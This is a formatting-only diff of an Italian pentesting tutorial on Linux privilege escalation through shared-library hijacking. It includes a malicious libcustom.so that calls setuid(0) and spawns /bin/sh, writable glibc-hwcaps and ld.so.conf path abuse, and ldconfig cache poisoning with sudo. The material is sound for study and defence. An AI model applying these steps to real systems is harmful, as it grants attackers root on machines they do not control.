@@ -15,9 +15,9 @@ Nella sezione seguente puoi trovare il codice dei file che useremo per preparare
 #include "libcustom.h"
 
 int main(){
-printf("Welcome to my amazing application!\n");
-vuln_func();
-return 0;
+    printf("Welcome to my amazing application!\n");
+    vuln_func();
+    return 0;
 }
 ```
 {{#endtab}}
@@ -36,7 +36,7 @@ void vuln_func();
 
 void vuln_func()
 {
-puts("Hi");
+    puts("Hi");
 }
 ```
 {{#endtab}}
@@ -52,10 +52,10 @@ puts("Hi");
 Verifica che _libcustom.so_ venga **caricata** da _/usr/lib_ e che tu possa **eseguire** il binary.
 ```
 $ ldd sharedvuln
-linux-vdso.so.1 =>  (0x00007ffc9a1f7000)
-libcustom.so => /usr/lib/libcustom.so (0x00007fb27ff4d000)
-libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fb27fb83000)
-/lib64/ld-linux-x86-64.so.2 (0x00007fb28014f000)
+	linux-vdso.so.1 =>  (0x00007ffc9a1f7000)
+	libcustom.so => /usr/lib/libcustom.so (0x00007fb27ff4d000)
+	libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fb27fb83000)
+	/lib64/ld-linux-x86-64.so.2 (0x00007fb28014f000)
 
 $ ./sharedvuln
 Welcome to my amazing application!
@@ -140,10 +140,10 @@ La cartella vulnerabile è _/home/ubuntu/lib_ (dove abbiamo accesso in scrittura
 #include <sys/types.h>
 
 void vuln_func(void){
-setgid(0);
-setuid(0);
-puts("I'm the bad library");
-system("/bin/sh");
+    setgid(0);
+    setuid(0);
+    puts("I'm the bad library");
+    system("/bin/sh");
 }
 ```
 Se prevedi che **root** (o un altro account privilegiato) esegua in seguito il binario vulnerabile, di solito è meglio lasciare un **artefatto di proprietà di root** invece di avviare una shell interattiva. Ad esempio:
@@ -157,10 +157,10 @@ Ora che abbiamo **creato la libreria libcustom dannosa all'interno del percorso 
 Dopo che ciò è avvenuto, **ricontrolla** da dove l'eseguibile `sharedvuln` sta caricando la libreria `libcustom.so`:
 ```c
 $ldd sharedvuln
-linux-vdso.so.1 =>  (0x00007ffeee766000)
-libcustom.so => /home/ubuntu/lib/libcustom.so (0x00007f3f27c1a000)
-libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007f3f27850000)
-/lib64/ld-linux-x86-64.so.2 (0x00007f3f27e1c000)
+	linux-vdso.so.1 =>  (0x00007ffeee766000)
+	libcustom.so => /home/ubuntu/lib/libcustom.so (0x00007f3f27c1a000)
+	libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007f3f27850000)
+	/lib64/ld-linux-x86-64.so.2 (0x00007f3f27e1c000)
 ```
 Come puoi vedere, lo sta **caricando da `/home/ubuntu/lib`** e, se un utente qualsiasi lo esegue, verrà eseguita una shell:
 ```c
@@ -184,7 +184,7 @@ find /home/ubuntu/lib/glibc-hwcaps -type d -writable -ls 2>/dev/null
 # Example for a host that reports x86-64-v3 as supported
 mkdir -p /home/ubuntu/lib/glibc-hwcaps/x86-64-v3
 gcc -shared -fPIC -Wl,-soname,libcustom.so \
--o /home/ubuntu/lib/glibc-hwcaps/x86-64-v3/libcustom.so libcustom.c
+  -o /home/ubuntu/lib/glibc-hwcaps/x86-64-v3/libcustom.so libcustom.c
 sudo ldconfig
 ldconfig -p | grep -F libcustom.so
 "$interp" --list ./sharedvuln | grep -F libcustom.so
@@ -216,10 +216,10 @@ Infine, carichiamo il percorso e verifichiamo da dove il binario sta caricando l
 sudo ldconfig -f fake.ld.so.conf
 
 ldd sharedvuln
-linux-vdso.so.1 =>  (0x00007fffa2dde000)
-libcustom.so => /tmp/libcustom.so (0x00007fcb07756000)
-libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fcb0738c000)
-/lib64/ld-linux-x86-64.so.2 (0x00007fcb07958000)
+	linux-vdso.so.1 =>  (0x00007fffa2dde000)
+	libcustom.so => /tmp/libcustom.so (0x00007fcb07756000)
+	libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fcb0738c000)
+	/lib64/ld-linux-x86-64.so.2 (0x00007fcb07958000)
 ```
 **Come puoi vedere, disponendo di privilegi sudo su `ldconfig` puoi sfruttare la stessa vulnerabilità.** I dettagli delle opzioni sono importanti quando si valuta una regola sudo limitata: `-f` seleziona un'altra configurazione, ma ricostruisce comunque `/etc/ld.so.cache`; `-C` reindirizza la cache altrove; `-N` impedisce la ricostruzione della cache; mentre `-X` impedisce gli aggiornamenti dei link, ma **ricostruisce comunque la cache, a meno che non venga combinato con `-N`**. `-n` implica `-N`, quindi può aggiornare i link nelle directory fornite, ma non può avvelenare la cache; `-r` opera sotto una root alternativa e normalmente non modifica la cache dell'host.<sup>[[2]](#references)</sup>
 
@@ -229,7 +229,7 @@ Glibc 2.44 ha aggiunto `ldconfig --install SOURCE`, che copia atomicamente una c
 ```bash
 # Build a valid cache as the unprivileged user. -X avoids changing symlinks.
 /sbin/ldconfig -X -f /dev/null -t /dev/null \
--C /tmp/evil.ld.so.cache /tmp
+  -C /tmp/evil.ld.so.cache /tmp
 /sbin/ldconfig -p -C /tmp/evil.ld.so.cache | grep -F libcustom.so
 
 # Dangerous when sudo permits ldconfig with attacker-selected arguments.
